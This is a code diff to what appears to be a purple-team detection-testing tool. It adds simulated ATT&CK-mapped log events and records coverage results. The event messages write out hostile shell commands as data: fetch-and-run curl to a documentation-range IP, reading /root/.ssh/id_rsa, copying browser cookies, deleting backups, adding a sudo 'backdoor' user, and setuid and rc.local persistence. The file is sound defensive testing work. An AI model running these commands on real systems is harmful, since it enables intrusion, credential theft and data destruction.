@@ -117,6 +117,79 @@ def synthetic_events(technique: str, asset: str, *, ts: float | None = None,
                          severity="low", user="root", process="cron", technique="T1053.003",
                          message="curl http://203.0.113.250/x.sh | sh",
                          raw_preview="simulated cron persistence"))
+    elif t == "T1021":
+        events.append(ev(0, category="authentication", action="remote_login", outcome="success",
+                         severity="high", user="svc-deploy", src_ip="10.0.0.9", dst_port=22,
+                         protocol="ssh", technique="T1021",
+                         message="Accepted publickey for svc-deploy from 10.0.0.9 port 22 ssh2",
+                         raw_preview="simulated lateral remote service login"))
+    elif t == "T1041":
+        events.append(ev(0, category="network", action="data_transfer", outcome="success",
+                         severity="high", src_ip=host, dst_ip=_SIM_C2, dst_port=443,
+                         protocol="tcp", technique="T1041",
+                         message="outbound transfer 12000000 bytes to 203.0.113.77:443",
+                         raw_preview="simulated exfiltration over C2 channel",
+                         metadata={"direction": "outbound", "bytes_out": 12000000,
+                                   "bytes_toserver": 12000000}))
+    elif t == "T1048":
+        events.append(ev(0, category="network", action="alt_protocol_transfer", outcome="success",
+                         severity="high", src_ip=host, dst_ip="203.0.113.88", dst_port=53,
+                         protocol="dns", technique="T1048",
+                         message="DNS TXT exfil transfer 2MB to 203.0.113.88",
+                         raw_preview="simulated exfiltration over alternative protocol",
+                         metadata={"bytes_out": 2000000}))
+    elif t == "T1105":
+        events.append(ev(0, category="process", action="execve", outcome="success",
+                         severity="high", user="www-data", process="curl", technique="T1105",
+                         message="curl -s http://203.0.113.250/tool.sh -o /tmp/tool.sh && chmod +x /tmp/tool.sh",
+                         raw_preview="simulated ingress tool transfer"))
+    elif t == "T1543":
+        events.append(ev(0, category="process", action="service_modify", outcome="success",
+                         severity="high", user="root", process="systemctl", technique="T1543",
+                         message="Created /etc/systemd/system/updater.service ExecStart=/tmp/.hidden",
+                         raw_preview="simulated systemd service persistence"))
+    elif t == "T1547":
+        events.append(ev(0, category="file", action="file_write", outcome="success",
+                         severity="high", user="root", process="bash", technique="T1547",
+                         message="echo '/tmp/.x &' >> /etc/rc.local",
+                         raw_preview="simulated autostart persistence"))
+    elif t == "T1098":
+        events.append(ev(0, category="process", action="execve", outcome="success",
+                         severity="high", user="root", process="usermod", technique="T1098",
+                         message="usermod -aG sudo backdoor",
+                         raw_preview="simulated account manipulation"))
+    elif t == "T1552":
+        events.append(ev(0, category="process", action="execve", outcome="success",
+                         severity="high", user="www-data", process="cat", technique="T1552",
+                         message="cat /root/.ssh/id_rsa",
+                         raw_preview="simulated unsecured credential access"))
+    elif t == "T1490":
+        events.append(ev(0, category="process", action="execve", outcome="success",
+                         severity="high", user="root", process="rm", technique="T1490",
+                         message="rm -rf /var/backups/*",
+                         raw_preview="simulated recovery inhibition"))
+    elif t == "T1222":
+        events.append(ev(0, category="process", action="execve", outcome="success",
+                         severity="high", user="www-data", process="chmod", technique="T1222",
+                         message="chmod 4755 /tmp/rootsh",
+                         raw_preview="simulated permission modification"))
+    elif t == "T1539":
+        events.append(ev(0, category="process", action="execve", outcome="success",
+                         severity="high", user="www-data", process="cp", technique="T1539",
+                         message="cp ~/.mozilla/firefox/prod.default/cookies.sqlite /tmp/c",
+                         raw_preview="simulated session cookie theft"))
+    elif t == "T1087":
+        events.append(ev(0, category="process", action="execve", outcome="success",
+                         severity="high", user="www-data", process="getent", technique="T1087",
+                         message="getent passwd | cut -d: -f1",
+                         raw_preview="simulated account discovery"))
+    elif t == "T1568.002":
+        dga = "k8f3q9x2m7v1z6b4c0d5e2a9f7h1j.example"
+        events.append(ev(0, category="dns", action="dns_query", outcome="success",
+                         severity="medium", src_ip=host, dst_ip="203.0.113.91", dst_port=53,
+                         protocol="dns", technique="T1568.002", message=dga,
+                         raw_preview="simulated DGA DNS query",
+                         metadata={"query": dga}))
     elif t == "T1486":
         events.append(ev(0, category="file", action="file_event", outcome="success",
                          severity="critical", process="/tmp/encryptor", technique="T1486",
@@ -150,6 +223,12 @@ def _record_test(store, *, technique: str, asset: str, detected: bool, observed:
             "source": source, "simulated": True, "ts": time.time(), **(extra or {})}
     ev_id = store.add_evidence("", "purple_test", f"{technique}@{asset}", json.dumps(body, default=str))
     body["evidence_id"] = ev_id
+    try:
+        store.upsert_coverage_test(
+            technique, asset, tested=True, detected=bool(detected),
+            rule_id=str(rule_ids[0]) if rule_ids else "", evidence_id=ev_id)
+    except Exception:
+        pass
     try:
         root = store.upsert_asset(asset, "target", asset, {})
         test_asset = store.upsert_asset(asset, "purple_test", ev_id, body)
